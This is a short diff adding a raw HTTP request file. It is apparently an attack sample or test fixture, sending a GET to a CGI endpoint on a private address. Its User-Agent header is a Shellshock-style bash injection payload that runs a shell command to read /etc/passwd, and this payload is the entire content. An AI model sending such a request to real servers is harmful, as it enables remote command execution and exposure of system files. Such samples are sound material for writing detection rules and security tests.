@@ -1,0 +1,4 @@
+GET /cgi-bin/status HTTP/1.1
+Host: 10.0.0.10
+User-Agent: () { :; }; /bin/bash -c 'cat /etc/passwd'
+
